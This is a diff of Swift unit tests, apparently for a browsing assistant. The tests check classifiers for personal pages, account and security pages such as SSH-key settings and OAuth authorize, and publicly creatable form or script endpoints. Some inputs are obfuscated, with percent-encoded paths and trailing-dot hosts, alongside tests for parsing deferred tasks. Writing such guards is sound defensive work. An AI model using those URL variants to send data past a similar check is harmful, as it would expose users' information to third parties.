+        for a in ["https://en.wikipedia.org/wiki/History_of_Portugal", "https://www.nytimes.com/2026/12/01/dining/your-best-pancakes.html", "https://www.theguardian.com/education/history"] { #expect(!Meant.isPersonal(u(a)), "\(a)") }
+        for a in ["https://www.youtube.com/playlist?list=WL", "https://www.amazon.com/gp/css/order-history", "https://www.amazon.com/gp/your-account/order-details", "https://www.amazon.com/gp/buyagain", "https://www.ebay.com/myb/PurchaseHistory"] { #expect(Meant.isPersonal(u(a)), "\(a)") }
+        // Under a name of their own.
+        for a in ["https://acme.atlassian.net/wiki/spaces/HR/pages/1", "https://acme.sharepoint.com/sites/x/a.docx", "https://acme.instructure.com/courses/1", "https://acme.lightning.force.com/lightning/r/Case/1", "https://acme.zendesk.com/agent/tickets/1", "https://blackboard.example.edu/ultra/stream", "https://jira.a.example/browse/X-1", "https://1.portal.a.example/", "https://us-east-1.console.aws.amazon.com/ec2"] { #expect(Meant.isPersonal(u(a), isSignedIn: false), "\(a)") }
+        // Where anybody can put up a page that gets what is entered there.
+        for (a, p) in [("https://forms.office.com/r/x", "forms.office.com"), ("https://forms.cloud.microsoft/r/x", "forms.cloud.microsoft"), ("https://script.google.com./macros/s/x/exec", "script.google.com"), ("https://docs.google.com/%66orms/d/e/x/viewform", "docs.google.com/forms"), ("https://docs.google.com/document/1", nil), ("https://outlook.office.com/mail/", nil)] as [(String, String?)] { #expect(Meant.published(u(a)) == p, "\(a)") }
+        for a in ["https://mine.example/my/orders", "https://app.mine.example/x", "https://www.notion.so/x", "https://docs.google.com/document/1", "https://mail.google.com/mail"] { #expect(Meant.isPersonal(u(a), isSignedIn: false), "\(a)") }
+        for a in ["https://github.com/settings/keys", "https://accounts.google.com/x", "https://a.example/account/security", "https://github.com/ada/repo/settings", "https://a.example/oauth/authorize?x=1", "https://a.example/#/settings/tokens"] { #expect(Meant.isAccount(u(a)), "\(a)") }
+        for a in ["https://docs.github.com/en/authentication/ssh", "https://a.example/news", "https://support.google.com/accounts/answer/1", "https://a.example/blog/2026/how-tokens-work"] { #expect(!Meant.isAccount(u(a)), "\(a)") }
+    }
+    /// Only these put a task off. Everything else is for now.
+    @Test func laterOnlyInTheirWords() {
+        for (s, g) in [("find me a flight to Rome later", "Find me a flight to Rome"), ("Later, clean up my downloads folder.", "Clean up my downloads folder"), ("after that, open YouTube", "Open YouTube"), ("when you're done, summarize this page", "Summarize this page"), ("open github once you're finished with that", "Open github"), ("open the video later", "Open the video"), ("check what's new when you're done", "Check what's new"), ("add book a table to your list", "Book a table"), ("add find me a flight to the queue", "Find me a flight"), ("find me a hotel in Lisbon and add it to the end of the queue", "Find me a hotel in Lisbon"), ("put this at the end of the line: write a note about the bridge", "Write a note about the bridge"), ("send the mail to Grace later", "Send the mail to Grace"), ("look for a table for two later", "Look for a table for two"), ("summarize it later", "Summarize it"), ("ok, do the translation, then please open my notes later on", nil)] as [(String, String?)] { #expect(g == nil || Words.later(s) == g, "\(s) \(Words.later(s) ?? "-")") }
+        for s in ["open up Sam's newest video", "add this video to watch later", "remind me later to call Grace", "add this song to the queue", "add milk to my shopping list", "find a later flight", "look up what happened later that day", "add milk to the list", "write a mail to Grace that I come later today", "find the video about queues", "is this open later tonight", "what comes after that", "see you later", "open the todo list", "check if it's going to rain later", "find a restaurant that's open later", "find restaurants open later", "look up what happened after that", "find out who won afterwards", "add buy milk to my to-do list", "add buy milk to my list", "find flights leaving later", "tell Grace I'll call her later", "send mom a message that I'll be home later", "reply to Bob that we can talk later", "email the dean that I'll send the form later", "write Grace that I can't make it until later", "tell Grace to call me later", "tell Grace I'll call her once it's done", "open it now, not later"] { #expect(Words.later(s) == nil, "\(s) \(Words.later(s) ?? "-")") }
+    }
+}
